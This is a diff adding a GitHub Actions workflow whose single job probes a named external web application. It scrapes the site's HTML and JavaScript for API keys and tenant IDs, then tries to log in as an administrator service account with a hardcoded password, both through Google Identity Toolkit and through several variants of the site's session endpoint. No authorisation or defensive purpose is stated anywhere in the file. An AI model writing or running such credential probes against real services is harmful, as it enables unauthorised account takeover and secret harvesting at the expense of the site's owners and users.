@@ -1,0 +1,30 @@
+name: artx-48139-gcip1
+on:
+  workflow_dispatch: {}
+permissions: {contents: read}
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - name: gcip-probe
+        shell: bash
+        run: |
+          set +e
+          B="https://enable-ops-main01.enable-technologies.app"
+          mkdir -p w
+          echo "=== FRONTEND HTML"
+          curl -s -m 20 -L -o w/idx.html -w "IDX %{http_code} %{size_download} %{url_effective}\n" "$B/"
+          head -c 500 w/idx.html; echo
+          echo "=== grep apiKey/tenantId"
+          grep -oE '(apiKey|api_key|tenantId|tenant_id|projectId)[^,]{0,120}' w/idx.html | head -20
+          echo "=== fetch main js"
+          for js in $(grep -oE '/assets/[^"]+\.js' w/idx.html | head -5); do echo "JS $js"; curl -s -m 20 -o w/js.txt -w "JSGET %{http_code} %{size_download}\n" "$B$js"; grep -oE 'apiKey[^,]{0,120}' w/js.txt | head -5; done
+          echo "=== identitytoolkit signInWithPassword with placeholder apikey"
+          curl -s -m 20 -X POST -H 'Content-Type: application/json' -d '{"email":"admin.serviceaccount@enable-ops-main01.enable-technologies.app","password":"Enable01!","returnSecureToken":true}' "https://identitytoolkit.googleapis.com/v1/accounts:signInWithPassword?key=gcip_apikey" -w "\nIT %{http_code}\n" | head -c 600
+          echo
+          echo "=== session variants"
+          for BODY in '{"email":"admin.serviceaccount@enable-ops-main01.enable-technologies.app","password":"Enable01!","identity_provider_id":"4a6655fc-95ba-44de-bc14-7762e93b7e44"}' '{"email":"admin.serviceaccount@enable-ops-main01.enable-technologies.app","password":"Enable01!","identity_provider_id":"4a6655fc-95ba-44de-bc14-7762e93b7e44","platform_tenant_id":"enable-ops-wmiuo"}' '{"user_name":"admin.serviceaccount@enable-ops-main01.enable-technologies.app","password":"Enable01!","identity_provider_id":"4a6655fc-95ba-44de-bc14-7762e93b7e44"}'; do
+            curl -s -m 30 -D w/hh -o w/bb -X POST -H 'Content-Type: application/json' -H 'Origin: https://enable-ops-main01.enable-technologies.app' -d "$BODY" "$B/api/security/session" -w "SESSV %{http_code}\n"
+            head -c 200 w/bb; echo
+          done
